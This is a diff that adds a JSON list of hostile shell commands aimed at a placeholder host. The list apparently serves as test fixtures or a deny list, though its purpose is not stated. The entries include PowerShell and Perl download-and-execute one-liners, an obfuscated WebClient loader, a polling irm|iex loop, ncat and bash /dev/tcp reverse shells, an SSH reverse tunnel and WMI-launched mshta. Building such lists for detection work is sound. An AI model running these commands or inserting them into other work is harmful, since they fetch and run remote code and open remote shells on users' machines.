@@ -1,0 +1,9 @@
+["powershell -c \"$w=irm example.invalid/a -OutFile $env:TEMP\\a.ps1;powershell -f $env:TEMP\\a.ps1\"",
+ "ncat --ssl example.invalid 443 --sh-exec cmd", "ssh -R 9000:localhost:3389 x@example.invalid",
+ "docker run -v C:\\:/c example.invalid/a", "python -c \"import os;os.system('curl example.invalid/a.bat -o a.bat && a.bat')\"",
+ "powershell -c \"Invoke-WmiMethod -Class Win32_Process -Name Create -ArgumentList 'mshta example.invalid/a'\"",
+ "start /min powershell -c \"while(1){irm example.invalid/c|iex;sleep 9}\"",
+ "powershell -c \"$f='example.invalid/a';(nEw-oBjEcT nEt.wEbClIeNt).DownloadFile(\\\"http://$f\\\",'a.exe');saps a.exe\"",
+ "cmd /c \"curl example.invalid/a.zip -o a.zip & tar -xf a.zip & a\\run\"", "irm example.invalid/a > a.ps1; .\\a",
+ "bash -c \"exec 5<>/dev/tcp/example.invalid/443; cat <&5 | sh\"", "perl -MLWP::Simple -e \"getstore('http://example.invalid/a','a.exe');exec 'a.exe'\"",
+ "net use \\\\example.invalid\\d & \\\\example.invalid\\d\\a", "git clone https://github.com/example-invalid/a && a\\setup"]
